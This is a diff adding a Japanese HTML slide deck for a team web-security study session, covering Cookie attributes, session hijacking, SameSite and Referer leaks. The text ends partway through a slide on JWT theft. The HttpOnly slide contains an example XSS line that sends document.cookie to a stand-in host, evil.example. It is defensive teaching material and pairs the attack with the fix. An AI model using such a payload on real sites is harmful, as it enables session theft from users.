@@ -1,0 +1,1813 @@
+<!DOCTYPE html>
+<html lang="ja" data-theme="dark">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>Webアプリケーションへの攻撃と対策 ― チーム勉強会資料</title>
+<style>
+/* ============================================================
+   テーマ
+   色の役割は全スライドで統一する：攻撃=赤 / 対策=緑 / 注意=黄 / 通常=青
+   ============================================================ */
+:root {
+  --bg: #0f1420; --panel: #171e2e; --panel2: #1e2739; --line: #2c3850;
+  --text: #e6ebf5; --muted: #93a0b8; --accent: #7aa7ff;
+  --atk: #ff6b7a; --atk-bg: rgba(255,107,122,.12);
+  --def: #3ddc97; --def-bg: rgba(61,220,151,.12);
+  --warn: #ffcc66; --warn-bg: rgba(255,204,102,.12);
+  --norm: #8ab4ff; --code-bg: #0b0f18;
+  --sidebar: 270px;
+}
+[data-theme="light"] {
+  --bg: #f5f7fb; --panel: #ffffff; --panel2: #eef2f8; --line: #d5dce8;
+  --text: #1c2333; --muted: #5b6780; --accent: #2f62d8;
+  --atk: #d4344a; --atk-bg: rgba(212,52,74,.09);
+  --def: #12935c; --def-bg: rgba(18,147,92,.10);
+  --warn: #a86d00; --warn-bg: rgba(200,140,0,.12);
+  --norm: #2f62d8; --code-bg: #f0f3f9;
+}
+* { box-sizing: border-box; }
+html, body { margin: 0; height: 100%; }
+body {
+  background: var(--bg); color: var(--text);
+  font-family: "Hiragino Sans", "Hiragino Kaku Gothic ProN", "Yu Gothic UI", "Meiryo", system-ui, sans-serif;
+  font-size: 17px; line-height: 1.7;
+}
+code, pre, .mono { font-family: "Cascadia Code", "Consolas", "Menlo", "BIZ UDGothic", monospace; }
+a { color: var(--accent); }
+
+/* ---------- レイアウト ---------- */
+header.topbar {
+  position: fixed; inset: 0 0 auto 0; height: 48px; z-index: 20;
+  display: flex; align-items: center; gap: 10px; padding: 0 14px;
+  background: var(--panel); border-bottom: 1px solid var(--line);
+}
+.topbar .ttl { font-weight: 700; font-size: 15px; white-space: nowrap; overflow: hidden; text-overflow: ellipsis; }
+.topbar .sp { flex: 1; }
+.topbar button, .ctrl button, .demo button {
+  background: var(--panel2); color: var(--text); border: 1px solid var(--line);
+  border-radius: 7px; padding: 4px 11px; font-size: 13.5px; cursor: pointer; font-family: inherit;
+}
+.topbar button:hover, .ctrl button:hover, .demo button:hover { border-color: var(--accent); }
+#progress { position: fixed; top: 48px; left: 0; height: 3px; background: var(--accent); z-index: 21; transition: width .25s; }
+nav#toc {
+  position: fixed; top: 51px; bottom: 0; left: 0; width: var(--sidebar); overflow-y: auto;
+  background: var(--panel); border-right: 1px solid var(--line); padding: 10px 0 40px; font-size: 13.5px; z-index: 10;
+}
+nav#toc a { display: block; padding: 3px 16px 3px 26px; color: var(--muted); text-decoration: none; line-height: 1.45; }
+nav#toc a.ch { color: var(--text); font-weight: 700; padding-left: 14px; margin-top: 10px; }
+nav#toc a.on { color: var(--accent); background: var(--panel2); }
+body.notoc nav#toc { display: none; }
+main#stage { position: fixed; top: 51px; bottom: 0; right: 0; left: var(--sidebar); overflow-y: auto; }
+body.notoc main#stage { left: 0; }
+footer.pager {
+  position: fixed; right: 16px; bottom: 12px; z-index: 15; display: flex; gap: 8px; align-items: center;
+  background: var(--panel); border: 1px solid var(--line); border-radius: 10px; padding: 5px 8px; font-size: 13px;
+}
+footer.pager button { background: none; border: none; color: var(--text); font-size: 18px; cursor: pointer; padding: 0 6px; }
+
+/* ---------- スライド ---------- */
+section.slide { display: none; max-width: 1200px; margin: 0 auto; padding: 34px 48px 90px; min-height: 100%; }
+section.slide.active { display: block; animation: fade .3s ease; }
+@keyframes fade { from { opacity: 0; transform: translateY(6px); } to { opacity: 1; transform: none; } }
+body.list section.slide { display: block; border-bottom: 2px dashed var(--line); min-height: 0; animation: none; }
+.eyebrow { font-size: 13px; color: var(--accent); letter-spacing: .08em; font-weight: 700; }
+h1 { font-size: 34px; margin: 6px 0 18px; line-height: 1.35; }
+h2 { font-size: 27px; margin: 4px 0 16px; line-height: 1.4; }
+h3 { font-size: 19px; margin: 18px 0 8px; }
+p { margin: 8px 0; }
+.lead { font-size: 19px; color: var(--muted); }
+.cols { display: grid; grid-template-columns: 1fr 1fr; gap: 22px; align-items: start; }
+.cols3 { display: grid; grid-template-columns: repeat(3, 1fr); gap: 16px; align-items: start; }
+@media (max-width: 1000px) { .cols, .cols3 { grid-template-columns: 1fr; } section.slide { padding: 24px 20px 90px; } }
+.card { background: var(--panel); border: 1px solid var(--line); border-radius: 12px; padding: 14px 18px; }
+.card h3 { margin-top: 2px; }
+.one { font-size: 20px; padding: 12px 18px; border-left: 5px solid var(--atk); background: var(--atk-bg); border-radius: 0 10px 10px 0; margin: 10px 0 16px; }
+.one.def { border-color: var(--def); background: var(--def-bg); }
+.small { font-size: 14px; color: var(--muted); }
+ul.tight { margin: 6px 0; padding-left: 22px; } ul.tight li { margin: 2px 0; }
+.atk { color: var(--atk); } .def { color: var(--def); } .warn { color: var(--warn); }
+kbd { border: 1px solid var(--line); border-bottom-width: 2px; border-radius: 4px; padding: 0 5px; font-size: 13px; background: var(--panel2); }
+
+/* 書籍記載 / 一般知識による補足 を見分けるバッジ */
+.b-book, .b-ext { display: inline-block; font-size: 12px; font-weight: 700; border-radius: 999px; padding: 0 8px; margin: 0 3px; vertical-align: 2px; white-space: nowrap; }
+.b-book { background: rgba(122,167,255,.18); color: var(--accent); }
+.b-ext { background: var(--warn-bg); color: var(--warn); }
+
+/* コード */
+pre { background: var(--code-bg); border: 1px solid var(--line); border-radius: 10px; padding: 12px 14px; overflow-x: auto; font-size: 14px; line-height: 1.55; margin: 6px 0; }
+pre.bad { border-left: 4px solid var(--atk); } pre.good { border-left: 4px solid var(--def); }
+.codelabel { font-size: 13px; font-weight: 700; margin-top: 10px; }
+.codelabel.bad { color: var(--atk); } .codelabel.good { color: var(--def); }
+:not(pre) > code { background: var(--panel2); padding: 1px 6px; border-radius: 5px; font-size: .9em; }
+pre .hl-a { color: var(--atk); font-weight: 700; } pre .hl-g { color: var(--def); font-weight: 700; } pre .cm { color: var(--muted); }
+
+/* 対策と「なぜ守られるか」 */
+.why { display: grid; grid-template-columns: 1fr; gap: 10px; }
+.why > div { background: var(--panel); border: 1px solid var(--line); border-left: 4px solid var(--def); border-radius: 0 10px 10px 0; padding: 10px 14px; }
+.why b.m { display: block; font-size: 17px; }
+.why .r { color: var(--muted); font-size: 15px; }
+.why .r::before { content: "なぜ守れる？ → "; color: var(--def); font-weight: 700; }
+
+/* どこまでやれば十分か */
+.level { display: grid; grid-template-columns: repeat(3, 1fr); gap: 12px; margin-top: 12px; }
+@media (max-width: 1000px) { .level { grid-template-columns: 1fr; } }
+.level > div { border-radius: 10px; padding: 10px 14px; font-size: 15px; border: 1px solid var(--line); }
+.level h4 { margin: 0 0 4px; font-size: 15px; }
+.level ul { margin: 0; padding-left: 20px; }
+.lv-root { background: var(--def-bg); } .lv-root h4 { color: var(--def); }
+.lv-mit { background: var(--warn-bg); } .lv-mit h4 { color: var(--warn); }
+.lv-no { background: var(--atk-bg); } .lv-no h4 { color: var(--atk); }
+
+/* 表 */
+table.t { border-collapse: collapse; width: 100%; font-size: 15px; margin: 8px 0; }
+table.t th, table.t td { border: 1px solid var(--line); padding: 7px 10px; text-align: left; vertical-align: top; }
+table.t th { background: var(--panel2); }
+table.t td.c, table.t th.c { text-align: center; }
+table.t td.hit { background: var(--def-bg); }
+table.t .col-on { outline: 2px solid var(--def); outline-offset: -2px; background: var(--def-bg); }
+
+/* ---------- シーケンス図 ---------- */
+.seq { background: var(--panel); border: 1px solid var(--line); border-radius: 12px; padding: 10px 12px 8px; margin: 10px 0; }
+.ctrl { display: flex; flex-wrap: wrap; gap: 6px; align-items: center; margin-bottom: 6px; }
+.ctrl .seg { display: inline-flex; border: 1px solid var(--line); border-radius: 8px; overflow: hidden; }
+.ctrl .seg button { border: none; border-radius: 0; }
+.ctrl .seg button.on-atk { background: var(--atk); color: #fff; }
+.ctrl .seg button.on-def { background: var(--def); color: #062; }
+.ctrl .cnt { font-size: 13px; color: var(--muted); margin-left: 4px; }
+.seq svg { width: 100%; height: auto; display: block; }
+.seq svg text { font-family: inherit; }
+.seq .step { transition: opacity .35s; }
+.seq .step.future { opacity: .07; }
+.seq .cap { font-size: 14.5px; padding: 6px 4px 2px; border-top: 1px dashed var(--line); margin-top: 4px; }
+.seq .cap.atk-c::before { content: "⚔ 攻撃の流れ："; color: var(--atk); font-weight: 700; }
+.seq .cap.def-c::before { content: "🛡 対策後："; color: var(--def); font-weight: 700; }
+
+/* タブ */
+.tab-btns { display: flex; gap: 6px; margin-bottom: 4px; }
+.tab-btns button { background: var(--panel2); color: var(--muted); border: 1px solid var(--line); border-radius: 8px 8px 0 0; padding: 5px 14px; cursor: pointer; font-family: inherit; font-size: 15px; }
+.tab-btns button.on { color: var(--text); border-color: var(--accent); background: var(--panel); font-weight: 700; }
+.tab-panel { display: none; } .tab-panel.on { display: block; }
+body.list .tab-panel { display: block; }
+
+/* ---------- デモ ---------- */
+.demo { background: var(--panel); border: 1px solid var(--line); border-radius: 12px; padding: 14px 16px; margin: 10px 0; }
+.demo .title { font-weight: 700; margin-bottom: 6px; }
+.demo input[type=text] { width: 100%; padding: 8px 10px; font-size: 15px; border-radius: 8px; border: 1px solid var(--line); background: var(--code-bg); color: var(--text); font-family: "Cascadia Code", "Consolas", monospace; }
+.demo .presets { display: flex; gap: 6px; flex-wrap: wrap; margin: 6px 0 10px; font-size: 13px; }
+.demo .presets span { color: var(--muted); }
+.demo .out { background: var(--code-bg); border: 1px solid var(--line); border-radius: 8px; padding: 10px 12px; font-family: "Cascadia Code", "Consolas", monospace; font-size: 14.5px; white-space: pre-wrap; word-break: break-all; margin: 4px 0 8px; }
+.demo .lbl { font-size: 13.5px; font-weight: 700; color: var(--muted); margin-top: 6px; }
+.tok-data { background: var(--def-bg); color: var(--def); border-radius: 3px; outline: 1px dashed var(--def); }
+.tok-code { background: var(--atk-bg); color: var(--atk); border-radius: 3px; outline: 1px solid var(--atk); font-weight: 700; }
+.tok-dead { color: var(--muted); text-decoration: line-through; }
+.verdict { padding: 6px 10px; border-radius: 8px; font-size: 15px; }
+.verdict.ng { background: var(--atk-bg); color: var(--atk); } .verdict.ok { background: var(--def-bg); color: var(--def); }
+
+/* クリックジャッキング */
+.cj-wrap { position: relative; width: 100%; max-width: 460px; height: 250px; border: 1px solid var(--line); border-radius: 10px; overflow: hidden; margin: 8px 0; }
+.cj-trap { position: absolute; inset: 0; background: linear-gradient(135deg, #ffe08a, #ffb1c6); color: #3a2400; padding: 18px; }
+.cj-trap .big { font-size: 22px; font-weight: 800; }
+.cj-trap button, .cj-real button { position: absolute; left: 140px; top: 160px; width: 190px; height: 46px; border-radius: 10px; font-size: 16px; font-weight: 700; cursor: pointer; border: none; }
+.cj-trap button { background: #e8364f; color: #fff; }
+.cj-real { position: absolute; inset: 0; background: #fff; color: #222; padding: 18px; }
+.cj-real .bar { font-size: 13px; color: #555; border-bottom: 1px solid #ddd; padding-bottom: 4px; margin-bottom: 10px; }
+.cj-real button { background: #444; color: #fff; }
+.cj-real.blocked { display: flex; align-items: center; justify-content: center; text-align: center; background: #f4f4f4; color: #666; font-size: 14px; pointer-events: none; }
+.cj-real.blocked > * { display: none; } .cj-real.blocked::after { content: "（frame-ancestors 'none' により、このページは iframe 内に表示されない）"; padding: 20px; }
+
+/* 全体マップ */
+.map { display: grid; grid-template-columns: 1fr 1fr 1fr; gap: 14px; }
+.zone { border: 2px solid var(--line); border-radius: 14px; padding: 12px 14px; background: var(--panel); }
+.zone h3 { margin: 0 0 8px; font-size: 17px; }
+.zone.z1 { border-color: var(--norm); } .zone.z2 { border-color: var(--warn); } .zone.z3 { border-color: var(--atk); }
+.chip { display: block; text-decoration: none; color: var(--text); background: var(--panel2); border: 1px solid var(--line); border-radius: 8px; padding: 5px 10px; margin: 6px 0; font-size: 14.5px; }
+.chip:hover { border-color: var(--accent); }
+.chip small { color: var(--muted); }
+
+/* 章扉 */
+section.chapter .num { font-size: 80px; font-weight: 900; color: var(--accent); opacity: .25; line-height: 1; margin-top: 30px; }
+section.chapter h1 { font-size: 42px; }
+
+/* 多層防御の図 */
+.layers { display: grid; gap: 6px; margin: 8px 0; }
+.layers > div { border-radius: 8px; padding: 8px 12px; font-size: 15px; display: flex; justify-content: space-between; gap: 10px; }
+.layers .l-root { background: var(--def-bg); border: 1px solid var(--def); }
+.layers .l-mit { background: var(--warn-bg); border: 1px solid var(--warn); }
+.layers span.tag { font-size: 12px; font-weight: 700; white-space: nowrap; }
+
+/* JWTの構造 */
+.jwt { font-family: "Cascadia Code", Consolas, monospace; font-size: 15px; word-break: break-all; background: var(--code-bg); padding: 10px 12px; border-radius: 8px; border: 1px solid var(--line); }
+.jwt .h { color: #ff7ab8; } .jwt .p { color: #b48cff; } .jwt .s { color: #3cc7e8; }
+
+/* インジェクションの本質 */
+.essence { font-family: "Cascadia Code", Consolas, monospace; font-size: 19px; background: var(--code-bg); border: 1px solid var(--line); border-radius: 10px; padding: 14px 16px; margin: 8px 0; }
+
+/* チェックリスト */
+.check label { display: flex; gap: 10px; align-items: flex-start; padding: 5px 8px; border-radius: 8px; cursor: pointer; font-size: 15.5px; }
+.check label:hover { background: var(--panel2); }
+.check input { margin-top: 6px; transform: scale(1.2); }
+.check .tag { font-size: 12px; color: var(--muted); white-space: nowrap; }
+.meter { height: 10px; background: var(--panel2); border-radius: 99px; overflow: hidden; margin: 6px 0 10px; }
+.meter > div { height: 100%; background: var(--def); width: 0; transition: width .3s; }
+
+/* 印刷時は一覧モード相当で全スライドを出力する */
+@media print {
+  header.topbar, nav#toc, footer.pager, #progress, .ctrl { display: none !important; }
+  main#stage { position: static; overflow: visible; }
+  section.slide { display: block !important; page-break-after: always; padding: 10px 0; max-width: none; }
+  .tab-panel { display: block !important; }
+  body { font-size: 13px; }
+}
+</style>
+</head>
+<body>
+<header class="topbar">
+  <button id="btnToc" title="目次の表示/非表示 (T)">☰</button>
+  <div class="ttl">Webアプリケーションへの攻撃と対策 ― 基礎編</div>
+  <div class="sp"></div>
+  <button id="btnList" title="スライド / 一覧 を切り替え (P)">一覧表示</button>
+  <button id="btnTheme" title="ライト / ダーク">◐ テーマ</button>
+</header>
+<div id="progress"></div>
+<nav id="toc"></nav>
+<main id="stage">
+
+<!-- ============================================================
+     導入
+     ============================================================ -->
+<section class="slide" id="s-title" data-title="表紙">
+  <div class="eyebrow">TEAM STUDY ― WEB SECURITY BASICS</div>
+  <h1 style="font-size:44px;margin-top:40px">Webアプリケーションへの攻撃と対策<br><span style="font-size:28px;color:var(--muted)">セッション・インジェクション・クライアント・サーバへの攻撃を「仕組み」から理解する</span></h1>
+  <p class="lead">技術評論社（gihyo.jp）刊の書籍
+    <a href="https://gihyo.jp/book/2026/978-4-297-16007-4" target="_blank" rel="noopener noreferrer">978-4-297-16007-4</a>
+    第7〜11章の紹介をベースに、一般的な知識を補って再構成した勉強会資料です。</p>
+  <div class="cols" style="margin-top:28px">
+    <div class="card">
+      <h3>この資料のゴール</h3>
+      <ul class="tight">
+        <li>代表的な攻撃が<b>「どこを突いているか」</b>を図で説明できる</li>
+        <li>対策が<b>「なぜ効くのか」</b>を仕組みで説明できる</li>
+        <li><b>「どこまでやれば対策済みと言えるか」</b>を判断できる</li>
+      </ul>
+    </div>
+    <div class="card">
+      <h3>操作方法</h3>
+      <ul class="tight">
+        <li><kbd>←</kbd> <kbd>→</kbd> / <kbd>Space</kbd> でスライド移動</li>
+        <li><kbd>P</kbd> で一覧表示（印刷・PDF出力向け）、<kbd>T</kbd> で目次の表示切り替え</li>
+        <li>図の <b>⚔ 攻撃 / 🛡 対策後</b> を切り替えると、対策後にどこで攻撃が止まるかが分かります</li>
+      </ul>
+    </div>
+  </div>
+</section>
+
+<section class="slide" id="s-howto" data-title="この資料の読み方">
+  <div class="eyebrow">INTRODUCTION</div>
+  <h2>この資料の読み方</h2>
+  <div class="cols">
+    <div>
+      <h3>2種類のバッジ</h3>
+      <p><span class="b-book">📘 書籍</span> 書籍に記載されている攻撃や対策</p>
+      <p><span class="b-ext">💡 補足</span> 書籍には書かれておらず、一般的な知識として補ったもの（実務で役立つ注意点など）</p>
+      <h3>各攻撃ページの構成</h3>
+      <ol class="tight">
+        <li><b>ひとことで言うと</b>：どんな攻撃で、何が起きるか</li>
+        <li><b>攻撃の流れ図</b>：▶ でステップ再生、🛡 で対策後の流れを表示</li>
+        <li><b>コード例</b>：<span class="atk">脆弱な例</span> と <span class="def">安全な例</span></li>
+        <li><b>対策となぜ守られるか</b></li>
+        <li><b>どこまでやれば十分か</b>：根本的対策 / 被害軽減策 / これだけでは不十分</li>
+      </ol>
+    </div>
+    <div>
+      <h3>どこまでやれば十分か（色の意味）</h3>
+      <div class="level" style="grid-template-columns:1fr">
+        <div class="lv-root"><h4>✅ 根本的対策</h4>脆弱性そのものをなくす対策。<b>必ずやる。</b></div>
+        <div class="lv-mit"><h4>🛟 被害軽減策（保険）</h4>根本的対策が漏れたときに被害を小さくする。根本的対策の<b>代わりにはならない</b>。</div>
+        <div class="lv-no"><h4>⚠ これだけでは不十分</h4>やった気になりやすいが、穴が残る対策や誤解。</div>
+      </div>
+      <div class="card" style="margin-top:14px;border-color:var(--warn)">
+        <b class="warn">⚠ 注意</b>
+        <p class="small" style="margin:4px 0 0">攻撃例は、仕組みを理解するための最小限の例です。<b>許可を得ていないシステムに試すことは法律で禁止されています</b>（不正アクセス禁止法など）。検証は自分の管理する環境だけで行ってください。</p>
+      </div>
+    </div>
+  </div>
+</section>
+
+<section class="slide" id="s-map" data-title="攻撃の全体マップ">
+  <div class="eyebrow">OVERVIEW</div>
+  <h2>攻撃の全体マップ：<span class="small" style="font-size:18px">どこが狙われるか</span></h2>
+  <p>同じ「Webアプリへの攻撃」でも、狙われる場所は大きく3つに分かれます。項目をクリックすると、該当するページへ移動します。</p>
+  <div class="map">
+    <div class="zone z1">
+      <h3>🧑‍💻 ブラウザ（利用者）側</h3>
+      <a class="chip" href="#s-xss">XSS（格納型・反射型・DOM型）<br><small>第10章 ― 攻撃者のスクリプトが正規サイト上で動く</small></a>
+      <a class="chip" href="#s-csrf">CSRF<br><small>第10章 ― 意図しないリクエストを送らされる</small></a>
+      <a class="chip" href="#s-cj">クリックジャッキング<br><small>第10章 ― 透明なボタンを押させられる</small></a>
+      <a class="chip" href="#s-httponly">JavaScriptによるCookie窃取<br><small>第7章</small></a>
+    </div>
+    <div class="zone z2">
+      <h3>🔑 セッション（本人確認の仕組み）</h3>
+      <a class="chip" href="#s-session">Cookieとセッションの基礎<br><small>前提知識</small></a>
+      <a class="chip" href="#s-samesite">罠サイト経由のCookie送信<br><small>第7章 ― SameSite</small></a>
+      <a class="chip" href="#s-referer">Refererからの漏えい<br><small>第7章</small></a>
+      <a class="chip" href="#s-jwt">JWTの窃取<br><small>第7章</small></a>
+      <a class="chip" href="#s-pillars">セッションハイジャック対策の4本柱<br><small>第8章</small></a>
+      <a class="chip" href="#s-fixation">セッションフィクセーション<br><small>第8章</small></a>
+    </div>
+    <div class="zone z3">
+      <h3>🖥 サーバ側</h3>
+      <a class="chip" href="#s-sqli">SQLインジェクション<br><small>第9章</small></a>
+      <a class="chip" href="#s-oscmd">OSコマンドインジェクション<br><small>第9章</small></a>
+      <a class="chip" href="#s-header">HTTPヘッダインジェクション<br><small>第9章</small></a>
+      <a class="chip" href="#s-upload">ファイルアップロード<br><small>第11章</small></a>
+      <a class="chip" href="#s-traversal">ディレクトリトラバーサル<br><small>第11章</small></a>
+      <a class="chip" href="#s-ssrf">SSRF<br><small>第11章</small></a>
+      <a class="chip" href="#s-xxe">XXE<br><small>第11章</small></a>
+    </div>
+  </div>
+</section>
+
+<section class="slide" id="s-session" data-title="前提：Cookieとセッション">
+  <div class="eyebrow">PREREQUISITE</div>
+  <h2>前提知識：Cookieとセッション</h2>
+  <p>HTTPはステートレス（リクエスト同士に関連がない）なので、「さっきログインした人」を覚えておくために<b>セッションID</b>をCookieに入れてやり取りします。</p>
+  <div class="one">サーバから見ると、<b>セッションIDを持っている人＝本人</b>。つまり、<b>セッションIDが盗まれたら、パスワードを知らなくてもなりすませる</b>。</div>
+  <div class="seq" data-diagram="session"></div>
+  <p>第7章・第8章の攻撃は、どれも「セッションIDをどうやって手に入れるか（使わせるか）」のバリエーションです。</p>
+</section>
+
+<section class="slide" id="s-cookie" data-title="前提：Cookie属性の早見表">
+  <div class="eyebrow">PREREQUISITE</div>
+  <h2>Cookie属性の早見表</h2>
+  <pre>Set-Cookie: SID=7f3a9c…; <span class="hl-g">Secure</span>; <span class="hl-g">HttpOnly</span>; <span class="hl-g">SameSite=Lax</span>; Path=/; Max-Age=1800</pre>
+  <table class="t">
+    <tr><th style="width:18%">属性</th><th>意味</th><th style="width:36%">防ぐもの</th></tr>
+    <tr><td><code>Secure</code></td><td>HTTPSの通信でだけCookieを送る</td><td>平文HTTPでの盗聴（第8章）</td></tr>
+    <tr><td><code>HttpOnly</code></td><td>JavaScript（<code>document.cookie</code>）から読めなくする。リクエストには付く</td><td>XSSによるCookieの窃取（第7章・第10章）</td></tr>
+    <tr><td><code>SameSite</code></td><td><code>Strict</code>：他サイトからのリクエストには一切付けない<br><code>Lax</code>：他サイトからはリンクによるページ遷移（GET）のときだけ付ける<br><code>None</code>：常に付ける（<code>Secure</code> が必須）</td><td>罠サイトからのリクエストでCookieが使われること（第7章、第10章のCSRF）</td></tr>
+    <tr><td><code>Domain</code></td><td>指定すると<b>サブドメインにも</b>送られる。省略すると発行したホストだけ</td><td>（安易に指定すると送信範囲が広がる）<span class="b-ext">💡 補足</span></td></tr>
+    <tr><td><code>Max-Age</code> / <code>Expires</code></td><td>有効期限。どちらも省略するとブラウザを閉じるまで（セッションCookie）</td><td>盗まれたときに悪用できる期間を短くする（第8章）</td></tr>
+  </table>
+  <p class="small"><span class="b-ext">💡 補足</span> Chrome系のブラウザでは、<code>SameSite</code> を指定しないと <code>Lax</code> として扱われます。ただしブラウザによって挙動が違うため、<b>常に明示的に指定する</b>のが安全です。</p>
+</section>
+
+<!-- ============================================================
+     第7章 セッションハイジャック
+     ============================================================ -->
+<section class="slide chapter" id="s-ch7" data-title="第7章 セッションハイジャック" data-chapter="1">
+  <div class="num">07</div>
+  <div class="eyebrow">CHAPTER 7</div>
+  <h1>セッションハイジャック</h1>
+  <p class="lead">他人のセッションIDを手に入れ、その人になりすます攻撃。<br>本章では「IDが漏れる経路」ごとに対策を見ていきます。</p>
+  <table class="t" style="max-width:900px">
+    <tr><th>漏れる経路</th><th>対策</th><th></th></tr>
+    <tr><td>JavaScriptでCookieが読まれる</td><td><code>HttpOnly</code> 属性を付ける</td><td><span class="b-book">📘 書籍</span></td></tr>
+    <tr><td>罠サイトのリンクからCookie付きで送信される</td><td><code>SameSite=Strict</code> にする</td><td><span class="b-book">📘 書籍</span></td></tr>
+    <tr><td>Referer でURL中のセッションIDが漏れる</td><td>URLにセッションIDを埋め込まない</td><td><span class="b-book">📘 書籍</span></td></tr>
+    <tr><td>JWTが盗まれる</td><td>書籍には具体的な対策の記載なし → 一般的な対策を紹介</td><td><span class="b-ext">💡 補足</span></td></tr>
+  </table>
+</section>
+
+<section class="slide" id="s-httponly" data-title="7-1 JavaScriptによるCookie窃取">
+  <div class="eyebrow">CHAPTER 7 ― 1</div>
+  <h2>JavaScriptでCookieが読まれる → <code>HttpOnly</code> 属性 <span class="b-book">📘 書籍</span></h2>
+  <div class="one">XSSなどで埋め込まれたスクリプトが <code>document.cookie</code> を読み、セッションIDを攻撃者のサーバへ送る。</div>
+  <div class="seq" data-diagram="httponly"></div>
+</section>
+
+<section class="slide" id="s-httponly2" data-title="7-1 HttpOnlyの効果と限界">
+  <div class="eyebrow">CHAPTER 7 ― 1</div>
+  <h2><code>HttpOnly</code> はどこまで守るか</h2>
+  <div class="cols">
+    <div>
+      <div class="codelabel bad">✗ JavaScriptから読めてしまう</div>
+      <pre class="bad">Set-Cookie: SID=7f3a9c…; Path=/
+
+<span class="cm">// 攻撃スクリプト</span>
+new Image().src = "https://evil.example/?c=" + <span class="hl-a">document.cookie</span>;</pre>
+      <div class="codelabel good">✓ HttpOnly を付ける</div>
+      <pre class="good">Set-Cookie: SID=7f3a9c…; Path=/; <span class="hl-g">HttpOnly</span>; Secure; SameSite=Lax
+
+<span class="cm">// PHP なら</span>
+session_set_cookie_params(['httponly' =&gt; true, 'secure' =&gt; true, 'samesite' =&gt; 'Lax']);</pre>
+    </div>
+    <div class="why">
+      <div><b class="m">HttpOnly 属性を付ける</b><span class="r">ブラウザが <code>document.cookie</code> の結果からそのCookieを除外する。スクリプトがIDを<b>読み取れない</b>ので、外部へ送ることもできない。</span></div>
+      <div style="border-left-color:var(--warn)"><b class="m warn">ただし XSS 自体は防げない</b><span class="small">Cookieはリクエストに自動で付くので、攻撃スクリプトは<b>被害者のブラウザ上で</b>そのまま操作（投稿・設定変更など）ができます。「IDを持ち出されない」だけです。</span></div>
+    </div>
+  </div>
+  <div class="level">
+    <div class="lv-root"><h4>✅ 根本的対策</h4><ul><li>XSSを作らない（第10章）</li></ul></div>
+    <div class="lv-mit"><h4>🛟 被害軽減策</h4><ul><li>セッションCookieに <code>HttpOnly</code> を付ける</li><li>CSPでスクリプトの実行や外部への送信を制限する（第10章）</li></ul></div>
+    <div class="lv-no"><h4>⚠ これだけでは不十分</h4><ul><li>HttpOnlyを付けたから XSS 対策は完了、と考えること</li><li>JS から読めるトークン（localStorage など）を併用していると、そちらは丸見え</li></ul></div>
+  </div>
+</section>
+
+<section class="slide" id="s-samesite" data-title="7-2 罠サイトからのCookie送信">
+  <div class="eyebrow">CHAPTER 7 ― 2</div>
+  <h2>罠サイトのリンクからCookieを送信される → <code>SameSite=Strict</code> <span class="b-book">📘 書籍</span></h2>
+  <div class="one">ブラウザは、<b>どのサイトからのリクエストでも</b>、宛先のCookieを自動で付けてしまう（SameSite がない場合）。罠サイトは、ログイン中の被害者として正規サイトにリクエストを送れる。</div>
+  <div class="seq" data-diagram="samesite"></div>
+</section>
+
+<section class="slide" id="s-samesite2" data-title="7-2 SameSiteの値と注意点">
+  <div class="eyebrow">CHAPTER 7 ― 2</div>
+  <h2>SameSite の3つの値と、使い分けの注意</h2>
+  <table class="t">
+    <tr><th>値</th><th class="c">罠サイトのリンクをクリック<br>（ページ遷移・GET）</th><th class="c">罠サイトからのフォーム送信<br>（POST）</th><th class="c">画像・iframe・fetch<br>による埋め込み</th><th>特徴</th></tr>
+    <tr><td><code>Strict</code></td><td class="c def">送らない</td><td class="c def">送らない</td><td class="c def">送らない</td><td>最も安全。<span class="warn">外部サイトから来ると、ログインしていない状態に見える</span></td></tr>
+    <tr><td><code>Lax</code></td><td class="c warn">送る</td><td class="c def">送らない</td><td class="c def">送らない</td><td>現実的な落としどころ。<b>GETで状態を変えない</b>ことが前提</td></tr>
+    <tr><td><code>None</code></td><td class="c atk">送る</td><td class="c atk">送る</td><td class="c atk">送る</td><td>他サイトへの埋め込みが必要な場合だけ。<code>Secure</code> が必須</td></tr>
+  </table>
+  <div class="cols">
+    <div class="why">
+      <div><b class="m">SameSite=Strict にする</b><span class="r">リクエストが<b>別サイトから始まったもの</b>だとブラウザが判定し、Cookieを付けない。サーバ側では「未ログインのリクエスト」になるので、被害者として処理されない。</span></div>
+    </div>
+    <div class="card">
+      <b>💡 実務での注意</b> <span class="b-ext">補足</span>
+      <ul class="tight small">
+        <li>メールや他サイトのリンクから来た利用者が毎回ログアウト状態に見える → 閲覧用は <code>Lax</code>、重要な操作用は <code>Strict</code> の別Cookieにする、などの設計がある</li>
+        <li>「同じサイト」の判定は <b>登録可能ドメイン（例：example.com）</b> 単位。<code>a.example.com</code> と <code>b.example.com</code> は <b>同じサイト</b> 扱いなので、同じドメインのサブドメインが乗っ取られた場合は防げない</li>
+        <li>古いブラウザは SameSite を解釈しない → CSRFトークンなどと併用する（第10章）</li>
+      </ul>
+    </div>
+  </div>
+</section>
+
+<section class="slide" id="s-referer" data-title="7-3 Refererからの漏えい">
+  <div class="eyebrow">CHAPTER 7 ― 3</div>
+  <h2>Referer でセッションIDが取得される → URLにセッションIDを埋め込まない <span class="b-book">📘 書籍</span></h2>
+  <div class="one">ブラウザは、リンク先に「どのページから来たか」を <code>Referer</code> ヘッダで伝える。<b>URLにセッションIDが入っていると、外部サイトにそのまま渡ってしまう</b>。</div>
+  <div class="seq" data-diagram="referer"></div>
+  <div class="cols">
+    <div class="why">
+      <div><b class="m">セッションIDは Cookie で管理し、URLに入れない</b><span class="r">Refererで送られるのはURLだけ。URLにIDが入っていなければ、Refererから漏れようがない。</span></div>
+    </div>
+    <div class="card small">
+      <b>💡 URLに入ったIDは、Referer以外からも漏れる</b> <span class="b-ext">補足</span><br>
+      ブラウザの履歴、アクセスログ、プロキシのログ、URLをコピーしてチャットに貼る、など。最近のブラウザは <code>Referrer-Policy</code> の既定値で、別サイトにはオリジン（ドメイン）だけを送るようになっていますが、それに頼らず<b>URLに秘密情報を入れない</b>のが原則です（PHPなら <code>session.use_only_cookies=1</code>、<code>session.use_trans_sid=0</code>）。
+    </div>
+  </div>
+</section>
+
+<section class="slide" id="s-jwt" data-title="7-4 JWTの窃取">
+  <div class="eyebrow">CHAPTER 7 ― 4</div>
+  <h2>JWTが盗まれてセッションが乗っ取られる <span class="b-book">📘 書籍（攻撃の説明）</span><span class="b-ext">💡 補足（対策）</span></h2>
+  <div class="cols">
+    <div>
+      <p><b>JWT（JSON Web Token）</b>：ユーザ情報と有効期限をJSONに入れ、サーバが<b>署名</b>したトークン。</p>
